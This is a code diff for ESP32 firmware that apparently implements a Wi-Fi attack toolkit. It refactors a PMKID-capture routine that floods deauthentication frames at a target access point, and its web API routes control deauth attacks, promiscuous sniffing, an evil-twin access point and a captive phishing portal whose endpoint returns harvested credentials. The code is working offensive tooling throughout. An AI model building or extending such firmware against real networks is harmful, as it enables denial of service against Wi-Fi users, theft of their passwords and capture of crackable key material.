@@ -102,6 +102,7 @@ static String stationMacForIp(const IPAddress& ip) {
 // full-handshake capture. Deauth auto-stops the moment a PMKID is captured.
 #define PMKID_WINDOW_MS 75000UL          // aggressive-deauth window, then release the channel
 static bool     s_pmkidOn = false;
+static bool     s_pmkidPending = false;  // start requested from the HTTP task, armed in loop
 static String   s_pmkidSsid, s_pmkidBssid;
 static uint8_t  s_pmkidCh = 1;
 static uint32_t s_pmkidUntil = 0;
@@ -111,14 +112,24 @@ static void pmkidSnifferCb(void* buf, wifi_promiscuous_pkt_type_t) {
   pmkidFeed(p->payload, p->rx_ctrl.sig_len);
 }
 
+// Called from the AsyncTCP HTTP handler: validate cheaply and DEFER the radio
+// work to pmkidBegin() in the loop task. Running esp_wifi_*/deauth/WiFi.softAP*
+// (via etStop) inside the async web-server task risks watchdog/LoadProhibited.
 static bool pmkidStart(const String& bssid, const String& ssid, uint8_t ch) {
   uint8_t mac[6];
   if (!parseMac(bssid, mac)) return false;
   if (ch == 0 || ch > 14) return false;
   if (ssid.length() == 0 || ssid.length() > 32) return false;
+  s_pmkidSsid = ssid; s_pmkidBssid = bssid; s_pmkidCh = ch;
+  s_pmkidPending = true;
+  return true;
+}
+
+// Runs in the loop task: claim the radio from the other modes and arm capture.
+static void pmkidBegin() {
   etStop();                                    // don't fight the evil-twin for the radio
   snifferStop();                               // release any general-sniffer promiscuous cb
-  s_pmkidSsid = ssid; s_pmkidBssid = bssid; s_pmkidCh = ch;
+  beaconStop();                                // free the AP airtime / channel
   pmkidReset();
   // No BSSID filter: on a mesh the deauthed client may re-associate to a SIBLING
   // node (same SSID, different BSSID), whose M1 still yields a valid PMKID. The
@@ -127,15 +138,15 @@ static bool pmkidStart(const String& bssid, const String& ssid, uint8_t ch) {
   esp_wifi_set_promiscuous(false);
   esp_wifi_set_promiscuous_rx_cb(pmkidSnifferCb);
   esp_wifi_set_promiscuous(true);
-  esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
+  esp_wifi_set_channel(s_pmkidCh, WIFI_SECOND_CHAN_NONE);
   deauthSetInterval(0);                          // aggressive: force many re-associations so the
-  deauthStart(bssid, ch, "", 0);                // AP re-emits M1 (this is what generates PMKIDs)
+  deauthStart(s_pmkidBssid, s_pmkidCh, "", 0);  // AP re-emits M1 (this is what generates PMKIDs)
   s_pmkidUntil = millis() + PMKID_WINDOW_MS;
   s_pmkidOn = true;
-  return true;
 }
 
 static void pmkidStop() {
+  s_pmkidPending = false;                       // cancel a not-yet-armed request too
   if (!s_pmkidOn) return;
   deauthStop();
   deauthSetInterval(100);
@@ -145,6 +156,7 @@ static void pmkidStop() {
 }
 
 static void pmkidTick() {
+  if (s_pmkidPending) { s_pmkidPending = false; pmkidBegin(); }
   if (!s_pmkidOn) return;
   // Stop the aggressive deauth the instant a PMKID is caught, or when the window
   // ends — either way the channel is released so the control panel becomes
@@ -187,7 +199,7 @@ static String widsAnalyzeJson() {
   for (int i = 0; i < m; i++) {
     String s = WiFi.SSID(i);
     strncpy(aps[i].ssid, s.c_str(), sizeof(aps[i].ssid) - 1); aps[i].ssid[sizeof(aps[i].ssid)-1]=0;
-    strncpy(aps[i].bssid, WiFi.BSSIDstr(i).c_str(), sizeof(aps[i].bssid) - 1);
+    strncpy(aps[i].bssid, WiFi.BSSIDstr(i).c_str(), sizeof(aps[i].bssid) - 1); aps[i].bssid[sizeof(aps[i].bssid)-1]=0;
     aps[i].enc = (uint8_t)WiFi.encryptionType(i);   // WIFI_AUTH_OPEN == 0
     aps[i].rssi = (int8_t)WiFi.RSSI(i);
     aps[i].ch = (uint8_t)WiFi.channel(i);
@@ -248,6 +260,9 @@ static void setupRoutes() {
   });
   server.on("/api/deauth/stop", HTTP_GET, [](AsyncWebServerRequest* r){ deauthStop(); ok(r); });
   server.on("/api/sniffer/start", HTTP_GET, [](AsyncWebServerRequest* r){
+    // the general sniffer owns the promiscuous callback + channel hopping, so it
+    // would silently break an in-progress evil-twin / PMKID capture — stop them.
+    etStop(); pmkidStop();
     snifferStart(qp(r,"ch","0").toInt(), qp(r,"secs","30").toInt()); ok(r);
   });
   server.on("/api/sniffer/stop", HTTP_GET, [](AsyncWebServerRequest* r){ snifferStop(); ok(r); });
@@ -261,7 +276,8 @@ static void setupRoutes() {
 
   // ---- portal (Phase 3) ----
   server.on("/api/portal/start", HTTP_GET, [](AsyncWebServerRequest* r){
-    ok(r, portalStart(qp(r,"ssid"), qp(r,"tmpl","router")));
+    // defer the softAP reconfig + delay to the loop task (portalTick)
+    ok(r, portalRequestStart(qp(r,"ssid"), qp(r,"tmpl","router")));
   });
   server.on("/api/portal/stop", HTTP_GET, [](AsyncWebServerRequest* r){ portalStop(); ok(r); });
   server.on("/api/portal/creds", HTTP_GET, [](AsyncWebServerRequest* r){ sendJson(r, portalCredsJson()); });
@@ -313,6 +329,7 @@ static void setupRoutes() {
     r->send(200, "application/json", "{\"ok\":true,\"correct\":" + String(n) + "}");
   });
   server.on("/api/eviltwin/start", HTTP_GET, [](AsyncWebServerRequest* r){
+    pmkidStop();                 // claim the radio from a PMKID run if one is active
     bool good = etStart(qp(r,"bssid"), qp(r,"ssid"), qp(r,"ch","0").toInt());
     ok(r, good);
   });
